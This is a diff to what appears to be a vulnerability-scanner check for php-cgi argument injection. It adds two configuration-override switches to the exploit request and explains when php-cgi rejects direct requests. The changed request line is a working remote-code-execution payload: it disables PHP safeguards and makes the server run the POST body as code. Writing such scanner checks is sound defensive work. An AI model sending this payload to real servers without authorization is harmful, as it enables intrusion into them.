@@ -18,6 +18,14 @@
 # produces (the body itself never contains it). Nothing is written, no command
 # runs. Intrusive (code is evaluated on the target) → `category: rce`.
 #
+# Addition to the NASL switch set: `-d cgi.force_redirect=0 -d
+# cgi.redirect_status_env=0` (Kingcope's apache-magika exploit, Metasploit
+# `php_cgi_arg_injection`). When the php-cgi binary itself is requested
+# (/cgi-bin/php5…) the web server sets no REDIRECT_STATUS and php-cgi refuses
+# with "Security Alert!" unless force_redirect is off, and `-n` drops php.ini so
+# the compiled default (on) always applies. The two switches are inert on the
+# `/index.php` Action-handler setup.
+#
 # Raw `tcp_connect`: the query must stay verbatim (`%3d`, `""`), an HTTP client
 # would re-encode it. TLS is wrapped automatically for https services.
 # Distinct from `php-cgi/CVE-2024-4577.yaml` (Windows soft-hyphen bypass of
@@ -70,7 +78,7 @@ steps:
     action: tcp_connect
     port: "{{port}}"
     timeout_secs: 10
-    send: "POST {{cgi_path}}?-d+allow_url_include%3don+-d+safe_mode%3doff+-d+suhosin.simulation%3don+-d+disable_functions%3d\"\"+-d+open_basedir%3dnone+-d+auto_prepend_file%3dphp://input+-n HTTP/1.0\r\nHost: {{target_host}}\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: {{inj.len}}\r\n\r\n{{inj.body}}"
+    send: "POST {{cgi_path}}?-d+allow_url_include%3don+-d+safe_mode%3doff+-d+suhosin.simulation%3don+-d+disable_functions%3d\"\"+-d+open_basedir%3dnone+-d+cgi.force_redirect%3d0+-d+cgi.redirect_status_env%3d0+-d+auto_prepend_file%3dphp://input+-n HTTP/1.0\r\nHost: {{target_host}}\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: {{inj.len}}\r\n\r\n{{inj.body}}"
     store_as: probe_resp
     loop:
       var: cgi_path
